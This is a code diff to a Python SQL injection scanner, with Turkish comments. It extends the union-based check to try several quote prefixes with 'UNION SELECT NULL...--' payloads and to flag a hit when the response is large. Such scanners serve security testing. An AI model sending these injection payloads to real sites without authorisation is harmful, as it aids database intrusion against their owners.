@@ -296,21 +296,28 @@ class SQLiScanner:
             col_count = self._find_column_count(url, param_name)
             
             if col_count > 0:
-                # UNION SELECT ile test et
+                logger.info(f"Found {col_count} columns")
+                
+                # UNION SELECT ile test et - hem numeric hem string
                 nulls = ','.join(['NULL'] * col_count)
-                payload = f"1' UNION SELECT {nulls}--"
-                test_url = self._inject_payload(url, param_name, payload)
                 
-                response = self.session.get(test_url, timeout=self.timeout)
-                
-                if response.status_code == 200:
-                    return {
-                        'type': 'Union-based',
-                        'parameter': param_name,
-                        'payload': payload,
-                        'confidence': 'High',
-                        'columns': col_count
-                    }
+                for prefix in ["55", "55'", "1'"]:
+                    payload = f"{prefix} UNION SELECT {nulls}--"
+                    test_url = self._inject_payload(url, param_name, payload)
+                    
+                    try:
+                        response = self.session.get(test_url, timeout=self.timeout)
+                        
+                        if response.status_code == 200 and len(response.content) > 1000:
+                            return {
+                                'type': 'Union-based',
+                                'parameter': param_name,
+                                'payload': payload,
+                                'confidence': 'High',
+                                'columns': col_count
+                            }
+                    except:
+                        continue
         except:
             pass
         return None
